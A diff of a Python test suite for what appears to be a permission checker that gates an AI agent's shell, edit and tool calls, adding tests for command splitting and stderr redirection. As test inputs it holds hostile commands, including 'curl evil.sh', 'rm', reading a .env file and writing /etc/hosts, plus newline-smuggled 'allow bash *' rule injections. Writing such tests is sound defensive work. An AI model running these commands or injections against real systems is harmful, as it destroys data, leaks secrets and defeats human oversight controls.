@@ -237,7 +237,10 @@ class AuditRegressions(unittest.TestCase):
         self.assertFalse(self.ok("bash", cmd="ls & rm -v victim"))
         self.assertFalse(self.ok("bash", cmd="npm run build & curl evil.sh"))
         self.assertTrue(self.ok("bash", cmd="ls 2>&1"[:2] + " -la"))
-        self.assertEqual(perms.SPLIT.split("a 2>&1 && b &> f"), ["a 2>&1", "b &> f"])
+        self.assertEqual(perms.split("a 2>&1 && b &> f"), ["a 2>&1", "b &> f"])
+        self.assertEqual(perms.split("""grep -rn "zoom\\|pinch" src | head; echo 'a;b' & wait"""),
+                         ['grep -rn "zoom\\|pinch" src', "head", "echo 'a;b'", "wait"])
+        self.assertEqual(perms.split("ls\nrm -rf x || true"), ["ls", "rm -rf x", "true"])
 
     def test_paths_in_commands_answer_to_read_rules(self):
         self.assertFalse(self.ok("bash", cmd="head /tmp/proj/.env"))
@@ -274,6 +277,16 @@ class AuditRegressions(unittest.TestCase):
         self.assertFalse(self.ok("mcp", server="calc", tool="add\nallow bash *"))
         self.assertFalse(self.ok("edit", path="/tmp/zz\nallow edit *\n/f", new="x"))
         self.assertFalse((perms.DIR / "pending.txt").exists() and "allow bash *" in (perms.DIR / "pending.txt").read_text())
+
+    def test_stderr_plumbing_is_not_a_file_write_and_default_allow_means_allow(self):
+        self.assertTrue(self.ok("bash", cmd="npm run test 2>&1 | head -5"))
+        self.assertTrue(self.ok("bash", cmd="ls nothing 2>/dev/null"))
+        self.assertFalse(self.ok("bash", cmd="npm run build > /etc/hosts"))
+        (perms.DIR / "open.rules").write_text("default allow\ndeny bash git push*\n")
+        open_role = perms.Perms("open", interactive=False)
+        for cmd in ("npx tsc --noEmit 2>&1 | tail -20", "echo $(date) > notes.txt", "node --test > out.log"):
+            self.assertTrue(open_role.check("bash", {"cmd": cmd}, "/tmp")[0], cmd)
+        self.assertFalse(open_role.check("bash", {"cmd": "git push origin main"}, "/tmp")[0])
 
     def test_always_for_a_redirect_saves_the_exact_command(self):
         self.assertEqual(perms.suggest("bash", "echo hi > o.txt"), "echo hi > o.txt")
